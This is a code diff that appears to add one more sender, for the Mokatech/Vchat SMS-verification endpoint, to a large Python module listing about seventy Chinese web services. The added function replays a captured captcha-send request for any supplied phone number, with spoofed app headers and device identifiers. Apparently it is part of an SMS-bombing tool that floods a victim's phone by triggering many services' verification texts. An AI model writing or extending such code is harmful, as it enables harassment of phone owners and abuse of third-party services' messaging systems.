@@ -4701,4 +4701,71 @@ def xingzhits(tab, browser, phone, dry_run=True):
     return None
 
 
-FUNCTIONS = [xunjie, shuidi, solarbe, chem17, yolanda, eheren, eqxiu, acadsoc, draw, douban, henhuo, hujiang, cctalk, neteasecg, juhe, tanwan, qzrc, muchong, jiemo, danke, jiuwei, ixingoo, hypergryph, jihuanshe, hulian120, yinghecloud, hosian, iskytrip, starrypro, gdccdz, ycfwcx, maogp, gaodun, jinnuodai, touker, guominpension, daoran, sxweiyong, vqiot, gzjingzhen, daojia, loncin, taichangwang, magneton, cqjjb, henankejia, qdjk, qmbabys, doctorbella, chuangyinzi, tangke2023, robopoet, hhsyl, linqi, isignet, weapp91160, jiliguala, kuaishou, duodian, budingscan, zubajiezuhao, yaofangwang, ps818, caiyun, bg84185858, echoic, dianjixinli, xingzhits]
+def mokatech(tab, browser, phone, dry_run=True):
+    """256 Mokatech / Vchat（vchat.mokatech.cn）——来自 GitHub LIuBaiDATA/data sub_2.py 的 send_mokatech 捕获重放
+
+    2026-12-26 实测（随机 138 手机号 + 非法号 12345 双测）：
+      POST https://vchat.mokatech.cn/account/captcha/sendv2?fu=bc4265d8-0656-4288-9fd6-be1ee2cc19ad
+        form: rtype=5&country=+86&phone=<phone>&type=1&geet_token=&_net_=wifi&…（完整表单见下方）
+        -> {"ec":0,"em":"success","timesec":…,"timezone":"UTC+8","data":{"ttl":60}}   # 成功
+      非法号 12345 -> {"ec":405,"em":"手机号格式输入错误",…}
+
+    成功判定：ec == 0 且 em == 'success'。
+    """
+    try:
+        import requests
+    except Exception as e:
+        logger.info(f'mokatech失败：缺少 requests（{e}）')
+        return None
+
+    s = requests.Session()
+    s.trust_env = False
+    s.proxies = {}
+    s.headers.update({
+        'User-Agent': 'Vchat/4.9.2.1 Android/2121 (PJE110; Android 16; Gapps 0; zh_CN; oppo; OnePlus)',
+        'accept-language': 'zh_CN',
+        'x-kv': 'f14dd39f',
+        'x-lv': '1',
+        'cache-control': 'no-cache',
+    })
+
+    if dry_run:
+        try:
+            r = s.get('https://vchat.mokatech.cn/', timeout=10)
+            logger.info(f'mokatech dry-run 通过（站点连通 HTTP {r.status_code}）')
+        except Exception as e:
+            logger.info(f'mokatech dry-run：连通性检查异常 {e}')
+        return None
+
+    ua = ('Mozilla/5.0 (Linux; Android 16; PJE110 Build/TP1A.220905.001; wv) '
+          'AppleWebKit/537.36 (KHTML, like Gecko) Version/4.0 Chrome/138.0.7204.179 Mobile Safari/537.36')
+    data = {
+        'rtype': '5', 'country': '+86', 'phone': phone, 'type': '1', 'geet_token': '',
+        '_net_': 'wifi', '_imei_': '', '_uid_': '36814e2e22d7f9a0',
+        '_oaid_': 'F1B4E3F9825A4A4DB468EBF1CA0FD6C38d167affd63c32abfa58766cb5017157',
+        '_mmuid_': 'eb0e046b0af2f600881115b687156d4f132cc512',
+        'browse_UA': ua, 'browser_UA': ua, 'room_mute': '0', 'channel_key': 'oppo',
+        'lat': '', 'lng': '',
+    }
+
+    try:
+        r = s.post('https://vchat.mokatech.cn/account/captcha/sendv2',
+                   params={'fu': 'bc4265d8-0656-4288-9fd6-be1ee2cc19ad'},
+                   data=data, timeout=15)
+        body = r.text
+    except Exception as e:
+        logger.info(f'mokatech失败：请求异常 {e}')
+        return None
+
+    logger.info(f'----mokatech{mask_phone(phone)}----：{body[:200]}')
+    try:
+        j = r.json()
+    except Exception:
+        return None
+    if j.get('ec') == 0 and j.get('em') == 'success':
+        return body
+    logger.info(f'mokatech失败：{j.get("em") or str(j)[:120]}')
+    return None
+
+
+FUNCTIONS = [xunjie, shuidi, solarbe, chem17, yolanda, eheren, eqxiu, acadsoc, draw, douban, henhuo, hujiang, cctalk, neteasecg, juhe, tanwan, qzrc, muchong, jiemo, danke, jiuwei, ixingoo, hypergryph, jihuanshe, hulian120, yinghecloud, hosian, iskytrip, starrypro, gdccdz, ycfwcx, maogp, gaodun, jinnuodai, touker, guominpension, daoran, sxweiyong, vqiot, gzjingzhen, daojia, loncin, taichangwang, magneton, cqjjb, henankejia, qdjk, qmbabys, doctorbella, chuangyinzi, tangke2023, robopoet, hhsyl, linqi, isignet, weapp91160, jiliguala, kuaishou, duodian, budingscan, zubajiezuhao, yaofangwang, ps818, caiyun, bg84185858, echoic, dianjixinli, xingzhits, mokatech]
